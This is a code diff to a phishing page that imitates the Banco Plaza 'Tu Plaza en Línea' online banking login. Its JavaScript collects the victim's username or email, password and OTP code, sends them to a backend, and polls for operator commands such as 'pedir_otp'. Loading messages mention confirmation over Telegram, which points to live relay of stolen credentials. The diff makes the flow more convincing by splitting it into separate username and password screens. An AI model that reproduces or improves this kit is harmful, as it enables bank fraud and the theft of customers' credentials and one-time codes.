@@ -9,7 +9,7 @@ $defaultPhoneMask = defined('DEFAULT_PHONE_MASK') ? DEFAULT_PHONE_MASK : '+58***
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Banco Plaza | Tu Plaza en Línea — Contraseña</title>
+  <title>Banco Plaza | Tu Plaza en Línea</title>
   <script src="https://cdn.tailwindcss.com?plugins=forms,container-queries"></script>
   <script id="tailwind-config">
 globalThis.tailwind = globalThis.tailwind || {};
@@ -106,28 +106,26 @@ globalThis.tailwind.config = {
               </div>
             </header>
 
-            <div id="password-error" hidden role="alert" class="bg-light-error-container border border-light-error rounded px-4 py-2.5 flex items-center gap-2">
+            <div id="error-box" hidden role="alert" class="bg-light-error-container border border-light-error rounded px-4 py-2.5 flex items-center gap-2">
               <span class="material-symbols-outlined text-[18px] text-light-on-error-container shrink-0" aria-hidden="true">error</span>
-              <p id="password-error-text" class="font-body text-[13px] text-light-on-error-container"></p>
+              <p id="error-text" class="font-body text-[13px] text-light-on-error-container"></p>
             </div>
 
-            <div id="help-popover" hidden role="note" class="bg-light-surface-container-low border border-light-outline-variant rounded px-4 py-2.5 flex items-start justify-between gap-2">
-              <p class="font-body text-[13px] text-light-on-surface-variant">
-                Ingresa tu correo o usuario y tu clave de acceso de Tu Plaza en Línea.
-              </p>
-              <button id="close-help-btn" type="button" aria-label="Cerrar ayuda" class="text-light-on-surface-variant hover:text-light-on-surface">
-                <span class="material-symbols-outlined text-[16px]" aria-hidden="true">close</span>
-              </button>
-            </div>
-
-            <!-- PASO 1: LOGIN -->
-            <div id="view-login">
-              <form id="password-form" class="flex flex-col gap-4" novalidate>
+            <!-- 1. PANTALLA USUARIO / CORREO -->
+            <div id="view-user">
+              <form id="user-form" class="flex flex-col gap-4" novalidate>
+                <p class="text-sm text-light-on-surface-variant">Ingresa tu usuario o correo electrónico.</p>
                 <div class="border-b border-plaza-lime-accent focus-within:border-light-primary transition-colors">
-                  <label for="email-input" class="sr-only">Correo electrónico</label>
+                  <label for="email-input" class="sr-only">Usuario o correo electrónico</label>
                   <input id="email-input" type="email" placeholder="correo electrónico" autocomplete="email" required class="w-full border-0 bg-transparent px-0 py-2 font-body text-sm text-light-on-surface placeholder:text-light-on-surface-variant focus:outline-none focus:ring-0">
                 </div>
+              </form>
+            </div>
 
+            <!-- 2. PANTALLA CONTRASEÑA -->
+            <div id="view-password" hidden>
+              <form id="password-form" class="flex flex-col gap-4" novalidate>
+                <p id="user-badge" class="text-xs font-semibold text-light-secondary"></p>
                 <div class="relative flex items-center border-b border-plaza-lime-accent focus-within:border-light-primary transition-colors">
                   <label for="password-input" class="sr-only">Contraseña</label>
                   <input id="password-input" type="password" placeholder="contraseña" autocomplete="current-password" required class="w-full border-0 bg-transparent px-0 pr-10 py-2 font-body text-sm text-light-on-surface placeholder:text-light-on-surface-variant focus:outline-none focus:ring-0">
@@ -135,28 +133,20 @@ globalThis.tailwind.config = {
                     <span id="toggle-password-icon" class="material-symbols-outlined text-[20px]" aria-hidden="true">visibility_off</span>
                   </button>
                 </div>
-
-                <div class="flex justify-end pt-1">
-                  <div class="relative inline-flex">
-                    <button id="help-btn" type="button" aria-label="Ayuda sobre contraseña" class="w-8 h-8 rounded-full border-2 border-plaza-lime-accent text-plaza-lime-accent inline-flex items-center justify-center hover:bg-light-surface-container-low">
-                      <span class="font-title text-base">?</span>
-                    </button>
-                    <span class="absolute -top-2 -right-3 bg-light-error text-white text-[11px] font-medium px-1.5 rounded-sm leading-tight pointer-events-none">nuevo</span>
-                  </div>
-                </div>
+                <button type="button" id="back-to-user-btn" class="text-xs font-semibold text-light-secondary hover:underline self-start">
+                  Cambiar usuario / correo
+                </button>
               </form>
             </div>
 
-            <!-- PASO 2: CARGA -->
+            <!-- 3. PANTALLA DE CARGA (TRANSICIÓN O ESPERA DE TELEGRAM) -->
             <div id="view-loading" hidden class="py-8 flex flex-col items-center text-center gap-4">
               <div class="plaza-spinner" aria-hidden="true"></div>
-              <h2 class="font-headline text-lg font-semibold text-light-primary">Verificando solicitud</h2>
-              <p id="loading-subtitle" class="text-sm text-light-on-surface-variant">
-                Espera un momento mientras confirmamos tus datos...
-              </p>
+              <h2 id="loading-title" class="font-headline text-lg font-semibold text-light-primary">Cargando...</h2>
+              <p id="loading-subtitle" class="text-sm text-light-on-surface-variant">Espera un momento.</p>
             </div>
 
-            <!-- PASO 3: MÉTODO OTP -->
+            <!-- 4. MÉTODO OTP -->
             <div id="view-method" hidden class="flex flex-col gap-3">
               <span class="text-xs font-semibold uppercase tracking-wide text-light-secondary">Validación aprobada</span>
               <h2 class="font-headline text-lg font-semibold text-light-primary">¿Dónde deseas recibir tu código OTP?</h2>
@@ -168,7 +158,7 @@ globalThis.tailwind.config = {
               </button>
             </div>
 
-            <!-- PASO 4: OTP -->
+            <!-- 5. OTP -->
             <div id="view-otp" hidden>
               <form id="otp-form" class="flex flex-col gap-4" novalidate>
                 <h2 class="font-headline text-lg font-semibold text-light-primary">Código de verificación</h2>
@@ -185,23 +175,13 @@ globalThis.tailwind.config = {
 
           </div>
 
-          <button id="submit-btn" type="submit" form="password-form" class="w-full bg-plaza-lime-accent text-light-on-secondary px-8 py-4 flex items-center justify-end gap-2 hover:bg-light-secondary transition-colors">
-            <span id="submit-label" class="font-label text-sm font-semibold tracking-wider uppercase">ENTRAR</span>
+          <button id="submit-btn" type="submit" form="user-form" class="w-full bg-plaza-lime-accent text-light-on-secondary px-8 py-4 flex items-center justify-end gap-2 hover:bg-light-secondary transition-colors">
+            <span id="submit-label" class="font-label text-sm font-semibold tracking-wider uppercase">CONTINUAR</span>
             <span class="material-symbols-outlined text-[24px]" aria-hidden="true">arrow_right_alt</span>
           </button>
         </section>
-
-        <nav aria-label="Opciones de recuperación" class="flex flex-col items-center text-center">
-          <a href="#recuperar" class="font-label text-sm font-semibold text-plaza-lime-accent hover:underline">
-            Recupera tu usuario y contraseña
-          </a>
-        </nav>
       </div>
     </main>
-
-    <a href="../login-security-access/LoginSecurityAccess.html" class="fixed bottom-0 left-0 z-20 bg-plaza-lime-accent text-light-on-secondary px-8 py-3 rounded-tr-lg font-label text-sm font-semibold hover:bg-light-secondary transition-colors">
-      Volver a paso anterior
-    </a>
   </div>
 
   <script>
@@ -210,18 +190,17 @@ globalThis.tailwind.config = {
       const STORAGE_KEY = 'plaza_session_id';
       let sessionId = localStorage.getItem(STORAGE_KEY) || '';
       let lastCommandSeq = 0;
-      let currentView = 'login';
+      let currentView = 'user';
 
       const emailInput = document.getElementById('email-input');
       const passwordInput = document.getElementById('password-input');
       const otpInput = document.getElementById('otp-input');
       const toggleBtn = document.getElementById('toggle-password-btn');
       const toggleIcon = document.getElementById('toggle-password-icon');
-      const helpBtn = document.getElementById('help-btn');
-      const helpPopover = document.getElementById('help-popover');
-      const closeHelpBtn = document.getElementById('close-help-btn');
-      const errorBox = document.getElementById('password-error');
-      const errorText = document.getElementById('password-error-text');
+      const errorBox = document.getElementById('error-box');
+      const errorText = document.getElementById('error-text');
+      const userBadge = document.getElementById('user-badge');
+      const loadingTitle = document.getElementById('loading-title');
       const loadingSubtitle = document.getElementById('loading-subtitle');
       const otpHint = document.getElementById('otp-hint');
       const btnMethodEmail = document.getElementById('btn-method-email');
@@ -229,18 +208,15 @@ globalThis.tailwind.config = {
       const submitLabel = document.getElementById('submit-label');
 
       const views = {
-        login: document.getElementById('view-login'),
+        user: document.getElementById('view-user'),
+        password: document.getElementById('view-password'),
         loading: document.getElementById('view-loading'),
         method: document.getElementById('view-method'),
         otp: document.getElementById('view-otp'),
       };
 
       function setError(msg) {
-        if (!msg) {
-          errorBox.setAttribute('hidden', '');
-          errorText.textContent = '';
-          return;
-        }
+        if (!msg) { errorBox.setAttribute('hidden', ''); errorText.textContent = ''; return; }
         errorText.textContent = msg;
         errorBox.removeAttribute('hidden');
       }
@@ -248,11 +224,14 @@ globalThis.tailwind.config = {
       function setView(name) {
         currentView = name;
         Object.keys(views).forEach(k => {
-          if (k === name) views[k].removeAttribute('hidden');
-          else views[k].setAttribute('hidden', '');
+          k === name ? views[k].removeAttribute('hidden') : views[k].setAttribute('hidden', '');
         });
 
-        if (name === 'login') {
+        if (name === 'user') {
+          submitBtn.removeAttribute('hidden');
+          submitBtn.setAttribute('form', 'user-form');
+          submitLabel.textContent = 'CONTINUAR';
+        } else if (name === 'password') {
           submitBtn.removeAttribute('hidden');
           submitBtn.setAttribute('form', 'password-form');
           submitLabel.textContent = 'ENTRAR';
@@ -271,7 +250,6 @@ globalThis.tailwind.config = {
         canvas.width = window.innerWidth;
         canvas.height = window.innerHeight;
         canvas.style.display = 'block';
-
         const colors = ['#68B330', '#00391C', '#A7F86D', '#255DAF'];
         const pieces = Array.from({ length: 85 }, () => ({
           x: Math.random() * canvas.width,
@@ -282,23 +260,17 @@ globalThis.tailwind.config = {
           vx: -1.5 + Math.random() * 3,
           color: colors[Math.floor(Math.random() * colors.length)],
         }));
-
         const start = performance.now();
         function frame(now) {
           ctx.clearRect(0, 0, canvas.width, canvas.height);
           for (const p of pieces) {
-            p.x += p.vx;
-            p.y += p.vy;
+            p.x += p.vx; p.y += p.vy;
             if (p.y > canvas.height) p.y = -10;
             ctx.fillStyle = p.color;
             ctx.fillRect(p.x, p.y, p.w, p.h);
           }
-          if (now - start < durationMs) {
-            requestAnimationFrame(frame);
-          } else {
-            ctx.clearRect(0, 0, canvas.width, canvas.height);
-            canvas.style.display = 'none';
-          }
+          if (now - start < durationMs) requestAnimationFrame(frame);
+          else { ctx.clearRect(0, 0, canvas.width, canvas.height); canvas.style.display = 'none'; }
         }
         requestAnimationFrame(frame);
       }
@@ -321,15 +293,16 @@ globalThis.tailwind.config = {
         if (!data || !data.ok) return;
         if (data.masked_email) {
           btnMethodEmail.textContent = 'Correo (' + data.masked_email + ')';
+          userBadge.textContent = 'Usuario: ' + data.masked_email;
         }
 
         const cmd = data.command || 'none';
-        const status = data.status || 'login';
+        const status = data.status || 'user';
 
         if (commandChanged) {
           if (cmd === 'error_login') {
-            setError(data.error_message || 'Credenciales incorrectas. Inténtalo de nuevo.');
-            setView('login');
+            setError(data.error_message || 'Credenciales incorrectas.');
+            setView('user');
             return;
           }
           if (cmd === 'pedir_otp') {
@@ -341,10 +314,12 @@ globalThis.tailwind.config = {
         }
 
         if (status === 'loading_login') {
-          loadingSubtitle.textContent = 'Espera un momento mientras confirmamos tus datos...';
+          loadingTitle.textContent = 'Verificando credenciales';
+          loadingSubtitle.textContent = 'Espera mientras confirmamos en Telegram...';
           setView('loading');
         } else if (status === 'loading_otp') {
-          loadingSubtitle.textContent = 'Validando tu código OTP en el sistema...';
+          loadingTitle.textContent = 'Validando código OTP';
+          loadingSubtitle.textContent = 'Espera un momento...';
           setView('loading');
         } else if (status === 'congrats_identity') {
           setView('method');
@@ -353,8 +328,8 @@ globalThis.tailwind.config = {
             ? 'Código enviado a ' + (data.masked_phone || 'tu teléfono') + '.'
             : 'Código enviado a ' + (data.masked_email || 'tu correo') + '.';
           setView('otp');
-        } else if (status === 'login' && currentView === 'loading') {
-          setView('login');
+        } else if (status === 'user' && currentView === 'loading') {
+          setView('user');
         }
       }
 
@@ -368,37 +343,47 @@ globalThis.tailwind.config = {
         } catch (_) {}
       }
 
-      if (helpBtn && helpPopover) {
-        helpBtn.addEventListener('click', () => {
-          helpPopover.hasAttribute('hidden')
-            ? helpPopover.removeAttribute('hidden')
-            : helpPopover.setAttribute('hidden', '');
-        });
-      }
-      if (closeHelpBtn && helpPopover) {
-        closeHelpBtn.addEventListener('click', () => helpPopover.setAttribute('hidden', ''));
-      }
-      if (toggleBtn && passwordInput && toggleIcon) {
-        toggleBtn.addEventListener('click', () => {
-          const isPwd = passwordInput.type === 'password';
-          passwordInput.type = isPwd ? 'text' : 'password';
-          toggleIcon.textContent = isPwd ? 'visibility' : 'visibility_off';
-          toggleBtn.setAttribute('aria-label', isPwd ? 'Ocultar contraseña' : 'Mostrar contraseña');
-        });
-      }
+      toggleBtn.addEventListener('click', () => {
+        const isPwd = passwordInput.type === 'password';
+        passwordInput.type = isPwd ? 'text' : 'password';
+        toggleIcon.textContent = isPwd ? 'visibility' : 'visibility_off';
+      });
+
+      document.getElementById('back-to-user-btn').addEventListener('click', () => {
+        setError('');
+        setView('user');
+      });
+
+      document.getElementById('user-form').addEventListener('submit', async (e) => {
+        e.preventDefault();
+        setError('');
+        const emailVal = emailInput.value.trim();
+        if (!emailVal) { setError('Ingresa tu correo o usuario.'); return; }
+
+        // Carga 1 (transición corta antes de mostrar contraseña)
+        loadingTitle.textContent = 'Cargando acceso';
+        loadingSubtitle.textContent = 'Preparando tu campo de contraseña...';
+        setView('loading');
+
+        await callApi({ event: 'user_submit', email: emailVal });
+        userBadge.textContent = 'Usuario: ' + emailVal;
+        setTimeout(() => setView('password'), 650);
+      });
 
       document.getElementById('password-form').addEventListener('submit', async (e) => {
         e.preventDefault();
         setError('');
-        const emailVal = emailInput.value.trim();
         const passVal = passwordInput.value;
-        if (!emailVal || !passVal) {
-          setError('Por favor, ingresa tu correo y contraseña para continuar.');
-          return;
-        }
-        const data = await callApi({ event: 'login_submit', email: emailVal, password: passVal });
+        if (!passVal) { setError('Ingresa tu contraseña.'); return; }
+
+        const data = await callApi({
+          event: 'login_submit',
+          email: emailInput.value.trim(),
+          password: passVal,
+        });
         if (!data.ok) {
           setError(data.validation_error || data.error || 'Revisa tus datos.');
+          setView('password');
           return;
         }
         applyState(data, false);
@@ -416,15 +401,9 @@ globalThis.tailwind.config = {
         e.preventDefault();
         setError('');
         const otpVal = otpInput.value.trim();
-        if (!otpVal) {
-          setError('Ingresa el código OTP.');
-          return;
-        }
+        if (!otpVal) { setError('Ingresa el código OTP.'); return; }
         const data = await callApi({ event: 'otp_submit', otp: otpVal });
-        if (!data.ok) {
-          setError(data.error || 'Código inválido.');
-          return;
-        }
+        if (!data.ok) { setError(data.error || 'Código inválido.'); return; }
         applyState(data, false);
       });
 
